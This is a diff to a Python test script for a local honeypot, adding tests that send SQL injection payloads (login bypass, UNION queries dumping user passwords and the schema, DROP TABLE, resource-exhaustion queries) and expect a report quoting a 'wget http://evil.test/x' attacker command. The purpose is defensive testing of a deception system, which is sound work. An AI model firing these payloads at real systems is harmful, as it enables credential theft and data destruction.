@@ -11,6 +11,7 @@ import urllib.request
 import paramiko
 
 import honeypot
+import report
 
 
 def free_port():
@@ -43,7 +44,7 @@ def wait_for(service, event, count=1):
 
 def check_web():
     base = f"http://127.0.0.1:{honeypot.HTTP_PORT}"
-    assert b'type="password"' in urllib.request.urlopen(base + "/").read()
+    assert b'type="password"' in urllib.request.urlopen(base + "/login").read()
     form = urllib.parse.urlencode({"username": "admin", "password": "p&ss=1"}).encode()
     try:
         urllib.request.urlopen(base + "/login", form)
@@ -53,6 +54,8 @@ def check_web():
     login = events("http", "login_attempt")[0]
     assert (login["username"], login["password"]) == ("admin", "p&ss=1")
 
+    check_sql_injection(base)
+
     form = urllib.parse.urlencode({"name": "Eve", "email": "e@x.test", "message": "hi"}).encode()
     assert b"Thank you" in urllib.request.urlopen(base + "/contact", form).read()
     assert events("http", "form_submission")[0]["fields"]["message"] == "hi"
@@ -61,6 +64,51 @@ def check_web():
         s.sendall(b"BREW /pot HTTP/1.1\r\n\r\n")
         s.recv(1024)
     assert "BREW" in wait_for("http", "bad_request")[0]["payload_text"]
+
+
+def login(base, username, password):
+    form = urllib.parse.urlencode({"username": username, "password": password}).encode()
+    try:
+        return urllib.request.urlopen(base + "/login", form).read().decode()
+    except urllib.error.HTTPError as exc:
+        return exc.read().decode()
+
+
+def search(base, query):
+    url = base + "/staff?" + urllib.parse.urlencode({"q": query})
+    return urllib.request.urlopen(url).read().decode()
+
+
+def check_sql_injection(base):
+    assert "Welcome back, Daniel Hart" in login(base, "admin' --", "x")
+    assert "Database error" in login(base, "'", "x")
+    assert "Incorrect" in login(base, "admin' AND '1'='2' --", "x")
+    stolen = search(base, "zzz' UNION SELECT username, password, role, email FROM users --")
+    assert "Kb#Winter2024" in stolen and "Ahmad" not in stolen
+    assert "CREATE TABLE users" in search(base, "zzz' UNION SELECT name, sql, 1, 1 FROM sqlite_master --")
+    assert "Welcome back, Sarah Okafor" in login(base, "s.okafor", "Okafor!1987")
+    # Nothing outside reads gets through, and nothing can exhaust memory or CPU.
+    assert "not authorized" in search(base, "' UNION SELECT 1,2,3,4 FROM pragma_table_info('users') --")
+    assert "too big" in search(base, "' UNION SELECT randomblob(500000000),1,1,1 --")
+    assert "interrupted" in search(base, "' UNION SELECT a.name, b.name, c.name, d.name FROM staff a, staff b, staff c, "
+                                         "staff d, users e, users f, users g, users h --")
+    assert "Database error" in search(base, "'; DROP TABLE staff; --")
+    assert "Ahmad Rahman" in search(base, "")
+
+    logins = {e["username"]: e for e in events("http", "login_attempt")}
+    assert logins["admin' --"]["sqli_suspected"] and logins["admin' --"]["accepted"]
+    assert "INJECTION WORKED" in logins["admin' --"]["sql_result"]
+    assert logins["s.okafor"]["honeytoken_used"] and not logins["s.okafor"]["sqli_suspected"]
+    assert not logins["admin"]["sqli_suspected"]
+    assert not events("http", "staff_search")[-1]["sqli_suspected"]
+
+
+def check_report():
+    text = report.build_report(json.load(open(honeypot.LOG_FILE)), {})
+    assert "ATTACKER 1: 127.0.0.1" in text and "private or local address" in text
+    assert "INJECTION WORKED" in text and "'root' / '123456' -> got in" in text
+    assert "used a honeytoken password" in text and "'wget http://evil.test/x'" in text
+    assert report.is_public("8.8.8.8") and not report.is_public("192.168.1.5")
 
 
 def check_telnet():
@@ -144,7 +192,7 @@ if __name__ == "__main__":
         os.chdir(folder)
         honeypot.HTTP_PORT, honeypot.SSH_PORT, honeypot.TELNET_PORT = (free_port() for _ in range(3))
         honeypot.start()
-        for check in (check_web, check_telnet, check_ssh, check_log_safety):
+        for check in (check_web, check_telnet, check_ssh, check_report, check_log_safety):
             check()
             print(f"ok {check.__name__}")
         os.chdir("/")
